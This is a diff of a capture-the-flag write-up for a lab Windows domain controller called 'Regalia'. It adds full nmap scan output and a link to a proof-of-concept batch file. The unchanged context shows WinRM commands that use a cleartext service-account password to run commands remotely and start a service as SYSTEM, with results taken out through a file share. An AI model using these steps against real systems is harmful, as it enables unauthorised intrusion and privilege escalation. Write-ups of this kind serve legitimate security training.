@@ -11,7 +11,10 @@ Regalia is a medium Windows domain controller running a PHP staff portal on IIS.
 ## Recon
 
 ```bash
-$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.28
+# Nmap 7.98 scan initiated Sun Dec 13 16:49:31 2026 as: nmap -Pn -p- --min-rate 2000 -T4 -oN nmap_full.txt 10.10.112.28
+Nmap scan report for 10.10.112.28
+Host is up (0.23s latency).
+Not shown: 65515 filtered tcp ports (no-response)
 PORT      STATE SERVICE
 53/tcp    open  domain
 80/tcp    open  http
@@ -33,7 +36,11 @@ PORT      STATE SERVICE
 60781/tcp open  unknown
 60798/tcp open  unknown
 60801/tcp open  unknown
+
+# Nmap done at Sun Dec 13 16:52:29 2026 -- 1 IP address (1 host up) scanned in 178.30 seconds
 ```
+
+The reverse name on this address is a stale platform PTR from an earlier spawn on the same lab IP, so we go by the IP and the service set.
 
 The port set is a domain controller. SMB confirms the host and domain.
 
@@ -133,6 +140,8 @@ $ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X \
 $ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X 'sc.exe start RoyalSyncSvc'
 [SC] StartService FAILED 1053:
 ```
+
+<strong>Download:</strong> [sr_exec.bat](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/regalia/sr_exec.bat)
 
 The 1053 is cosmetic. cmd exits without a service dispatcher, so the service manager reports a timeout, but the copy already ran as SYSTEM. The RegistryBackup$ share carries the result out:
 
